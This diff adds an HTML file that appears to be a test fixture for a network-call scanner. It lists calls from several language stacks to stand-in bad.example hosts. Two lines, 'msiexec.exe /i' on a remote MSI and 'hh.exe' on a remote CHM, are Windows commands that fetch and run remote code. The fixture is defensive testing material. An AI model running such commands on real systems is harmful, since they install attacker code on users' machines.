@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#167)</title></head>
+<body>
+<footer>
+  <pre>
+  msiexec.exe /i https://m167-native-msiexec.bad.example/pkg.msi
+  hh.exe https://m167-native-hh.bad.example/help.chm
+  </pre>
+  // Swift / macOS leftovers
+  ASWebAuthenticationSession(url: URL(string: "https://m167-swift-aswebauth.bad.example/auth"), callbackURLScheme: nil)
+  NSWorkspace.shared.open(URL(string: "https://m167-macos-nsworkspace.bad.example/doc"))
+  // .NET HttpClient leftover
+  await client.GetAsync("https://m167-dotnet-httpclient-getasync.bad.example/api");
+  // Android image/HTTP loaders
+  Picasso.get().load("https://m167-android-picasso.bad.example/a.png");
+  Glide.with(ctx).load("https://m167-android-glide.bad.example/b.png");
+  <script>
+  $.get(`https://m167-js-jquery-get-tpl.bad.example/x`);
+  GM_xmlhttpRequest({ url: `https://m167-js-gm-xmlhttp-tpl.bad.example/y` });
+  </script>
+</footer>
+</body>
+</html>
